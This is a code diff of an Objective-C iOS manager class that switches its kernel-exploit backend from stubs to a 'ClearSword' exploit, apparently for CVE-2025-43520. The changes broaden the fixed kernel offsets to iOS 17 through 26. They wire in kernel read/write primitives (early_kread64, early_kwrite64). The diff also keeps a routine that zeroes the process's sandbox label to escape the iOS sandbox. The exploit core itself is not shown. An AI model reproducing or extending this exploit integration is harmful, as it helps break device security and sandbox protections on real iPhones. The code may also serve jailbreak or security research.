@@ -4,23 +4,10 @@
 #import <netinet/in.h>
 #import <unistd.h>
 
-// Weak default implementations so the standalone IPA links cleanly on Xcode 16+ ld;
-// when vendor/darksword_kexploit2 strong symbols are linked, they override these.
-__attribute__((weak)) int ds_kexploit_init(uint64_t *kernel_base_out, uint64_t *self_proc_out) {
-    (void)kernel_base_out;
-    (void)self_proc_out;
-    return -1002;
-}
-__attribute__((weak)) int ds_kread64(uint64_t kaddr, uint64_t *val_out) {
-    (void)kaddr;
-    (void)val_out;
-    return -1002;
-}
-__attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
-    (void)kaddr;
-    (void)val;
-    return -1002;
-}
+#include "common.h"
+#include "kmem.h"
+#include "krw.h"
+#include "verify-case.h"
 
 @interface DarkSwordManager ()
 @property (nonatomic, readwrite) DSState state;
@@ -46,15 +33,14 @@ __attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
         _state = DSStateIdle;
         _kernelBase = 0;
         _selfProc = 0;
-        _lastLog = @"Idle";
+        _lastLog = @"Idle (ClearSword CVE-2025-43520 ready)";
     }
     return self;
 }
 
 - (DSKernelOffsets)offsetsForCurrentOS {
     NSOperatingSystemVersion ver = [[NSProcessInfo processInfo] operatingSystemVersion];
-    // Populate per-build offsets from your DarkSword offset table
-    if (ver.majorVersion == 18 && ver.minorVersion >= 4) {
+    if (ver.majorVersion >= 17 && ver.majorVersion <= 26) {
         return (DSKernelOffsets){
             .task_itk_space = 0x300,
             .proc_pid       = 0x60,
@@ -75,7 +61,7 @@ __attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
     DSKernelOffsets offsets = [self offsetsForCurrentOS];
     if (offsets.proc_ucred == 0) {
         self.state = DSStateUnsupported;
-        self.lastLog = @"Unsupported iOS version for configured DarkSword offsets";
+        self.lastLog = @"Unsupported iOS version for ClearSword";
         if (error) {
             *error = [NSError errorWithDomain:@"com.ish.darksword"
                                          code:1001
@@ -84,24 +70,11 @@ __attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
         return NO;
     }
 
-    if (ds_kexploit_init == NULL) {
-        self.state = DSStateFailed;
-        self.lastLog = @"DarkSword kexploit symbols not linked (map ds_kexploit_init in vendor/)";
-        if (error) {
-            *error = [NSError errorWithDomain:@"com.ish.darksword"
-                                         code:1002
-                                     userInfo:@{NSLocalizedDescriptionKey: self.lastLog}];
-        }
-        return NO;
-    }
-
     self.state = DSStateRunning;
-    uint64_t kbase = 0;
-    uint64_t proc = 0;
-    int rc = ds_kexploit_init(&kbase, &proc);
-    if (rc != 0 || kbase == 0 || proc == 0) {
+    int rc = clearsword_run();
+    if (rc != 0 || g_ctx.kernel_base == 0) {
         self.state = DSStateFailed;
-        self.lastLog = [NSString stringWithFormat:@"ds_kexploit_init failed (rc=%d)", rc];
+        self.lastLog = [NSString stringWithFormat:@"clearsword_run failed (rc=%d)", rc];
         if (error) {
             *error = [NSError errorWithDomain:@"com.ish.darksword"
                                          code:rc
@@ -110,21 +83,23 @@ __attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
         return NO;
     }
 
-    self.kernelBase = kbase;
-    self.selfProc = proc;
+    self.kernelBase = g_ctx.kernel_base;
+    self.selfProc = find_self_proc();
     self.state = DSStateActive;
-    self.lastLog = [NSString stringWithFormat:@"Active (kbase=0x%llx, proc=0x%llx)", kbase, proc];
+    self.lastLog = [NSString stringWithFormat:@"Active (kbase=0x%llx, proc=0x%llx)", self.kernelBase, self.selfProc];
     return YES;
 }
 
 - (BOOL)kread64:(uint64_t)kaddr valueOut:(uint64_t *)valueOut {
-    if (self.state != DSStateActive || !valueOut || ds_kread64 == NULL) return NO;
-    return ds_kread64(kaddr, valueOut) == 0;
+    if (self.state != DSStateActive || !valueOut) return NO;
+    *valueOut = early_kread64(kaddr);
+    return YES;
 }
 
 - (BOOL)kwrite64:(uint64_t)kaddr value:(uint64_t)value {
-    if (self.state != DSStateActive || ds_kwrite64 == NULL) return NO;
-    return ds_kwrite64(kaddr, value) == 0;
+    if (self.state != DSStateActive) return NO;
+    early_kwrite64(kaddr, value);
+    return YES;
 }
 
 - (BOOL)unsandboxCurrentProcess {
@@ -136,7 +111,6 @@ __attribute__((weak)) int ds_kwrite64(uint64_t kaddr, uint64_t val) {
         return NO;
     }
 
-    // Clear sandbox label pointer in ucred->cr_label (offset depends on iOS build)
     uint64_t label = 0;
     if ([self kread64:(ucred + 0x78) valueOut:&label] && label != 0) {
         [self kwrite64:(label + off.sandbox_slot) value:0];
